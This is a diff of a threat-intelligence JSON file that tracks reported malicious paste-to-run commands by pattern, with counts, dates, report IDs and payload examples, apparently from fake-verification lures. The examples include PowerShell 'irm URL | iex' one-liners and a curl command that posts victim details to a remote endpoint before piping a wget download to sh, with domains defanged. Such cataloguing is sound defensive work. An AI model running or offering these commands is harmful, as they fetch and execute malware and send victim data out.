@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 65,
-    "ReportCount": 65,
+    "DistinctPayloadCount": 66,
+    "ReportCount": 66,
     "FirstSeen": "2026-11-24T17:13:14.656000+00:00",
-    "LastSeen": "2026-11-29T01:55:18.434000+00:00",
+    "LastSeen": "2026-11-29T17:38:57.424000+00:00",
     "ReportIds": [
       "cmwuye3j107k00nmls10wj0uc",
       "cmwv1s4cm0azn0nmlkv8b9b53",
@@ -70,7 +70,8 @@
       "cmx15wqgc07ej0oml78gl6ut7",
       "cmx16dgt607rn0oml2o5stbnj",
       "cmx16m8dj07yr0oml6lgin9tj",
-      "cmx16svtr085u0oml5c7jy43x"
+      "cmx16svtr085u0oml5c7jy43x",
+      "cmx24ifb703qi0oml39ea723j"
     ],
     "PayloadExamples": [
       "(irm 'https://cfverification[.]com/8pchkbdes5/0092e398076894fb')|iex",
@@ -86,6 +87,7 @@
       "(irm 'https://cfverification[.]com/8pchkbdes5/5d8aab780283c5b1')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/67416cd003c63d88')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/6ae84369bb5aa5a7')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/6d9c37787a9f985a')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/818d8759cf847792')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/9182cb1d2e32bddb')|iex",
       "(irm 'https://cfverification[.]com/8pchkbdes5/a0fdecfa42aa3775')|iex",
@@ -280,6 +282,35 @@
     ]
   },
   {
+    "Pattern": "irm '<URL>' | iex;",
+    "DistinctPayloadCount": 9,
+    "ReportCount": 9,
+    "FirstSeen": "2026-11-28T19:34:41.073000+00:00",
+    "LastSeen": "2026-11-29T17:34:49.416000+00:00",
+    "ReportIds": [
+      "cmx0t7ecu008g0omle0gmfcxn",
+      "cmx0tfj8v00jp0oml0cy8f2u5",
+      "cmx0tr03b01720omly5ty9jpy",
+      "cmx19np7909le0omlvh9m4rbm",
+      "cmx244gvt03ev0oml1jlyvox0",
+      "cmx244yfq03g60omlpf7uesof",
+      "cmx246mo503h80omloymzwh99",
+      "cmx247pht03ir0omlmdaebhdq",
+      "cmx24d3vs03p00omliex5fnl9"
+    ],
+    "PayloadExamples": [
+      "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
+      "irm 'https://clk22[.]rest/W7he4xC2xWkjrJ4z=f1563e8e79fbea82' | iex;",
+      "irm 'https://fauilinga[.]icu/RQLdSm05DUU1Ks4z=3ec99896b3486571' | iex;",
+      "irm 'https://fauilinga[.]icu/ZKyVjBPKFcSQiMnb=ed4eb00a9aca8dd5' | iex;",
+      "irm 'https://fauilinga[.]icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006' | iex;",
+      "irm 'https://fauilinga[.]icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88' | iex;",
+      "irm 'https://fauilinga[.]icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0' | iex;",
+      "irm 'https://fauilinga[.]icu/tagSdj_i8rdA6aMN=3b43dcb913814364' | iex;",
+      "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;"
+    ]
+  },
+  {
     "Pattern": "curl -sL -d \"id=<UUID>&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=<ENCODED_URL>&os=Linux%20x86_64&lastVisitAt=<TIMESTAMP>&lastShellAt=<TIMESTAMP>\" \"<URL>\" && wget -qO- '<URL>' -L | sh",
     "DistinctPayloadCount": 8,
     "ReportCount": 8,
@@ -304,33 +335,6 @@
       "curl -sL -d \"id=bc759bae-8f26-4220-8046-410284017e55&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]ascent[.]se%2F&os=Linux%20x86_64&lastVisitAt=2026-11-24T19%3A30%3A35.746Z&lastShellAt=2026-11-24T19%3A30%3A35.746Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=c3ce6ff9-62d8-4db8-abc8-456006e2de46&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]isuzucorluservis[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-27T07%3A52%3A28.414Z&lastShellAt=2026-11-27T07%3A52%3A28.414Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
       "curl -sL -d \"id=f531946a-3171-4d0b-a8cf-bd13a39f3016&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fbluecrvilla[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-11-29T03%3A49%3A39.438Z&lastShellAt=2026-11-29T03%3A49%3A39.438Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh"
-    ]
-  },
-  {
-    "Pattern": "irm '<URL>' | iex;",
-    "DistinctPayloadCount": 8,
-    "ReportCount": 8,
-    "FirstSeen": "2026-11-28T19:34:41.073000+00:00",
-    "LastSeen": "2026-11-29T17:30:37.452000+00:00",
-    "ReportIds": [
-      "cmx0t7ecu008g0omle0gmfcxn",
-      "cmx0tfj8v00jp0oml0cy8f2u5",
-      "cmx0tr03b01720omly5ty9jpy",
-      "cmx19np7909le0omlvh9m4rbm",
-      "cmx244gvt03ev0oml1jlyvox0",
-      "cmx244yfq03g60omlpf7uesof",
-      "cmx246mo503h80omloymzwh99",
-      "cmx247pht03ir0omlmdaebhdq"
-    ],
-    "PayloadExamples": [
-      "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
-      "irm 'https://fauilinga[.]icu/RQLdSm05DUU1Ks4z=3ec99896b3486571' | iex;",
-      "irm 'https://fauilinga[.]icu/ZKyVjBPKFcSQiMnb=ed4eb00a9aca8dd5' | iex;",
-      "irm 'https://fauilinga[.]icu/ZcUqC4D8Wrm8Wfol=1e3b24aa0c55c006' | iex;",
-      "irm 'https://fauilinga[.]icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88' | iex;",
-      "irm 'https://fauilinga[.]icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0' | iex;",
-      "irm 'https://fauilinga[.]icu/tagSdj_i8rdA6aMN=3b43dcb913814364' | iex;",
-      "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;"
     ]
   },
   {
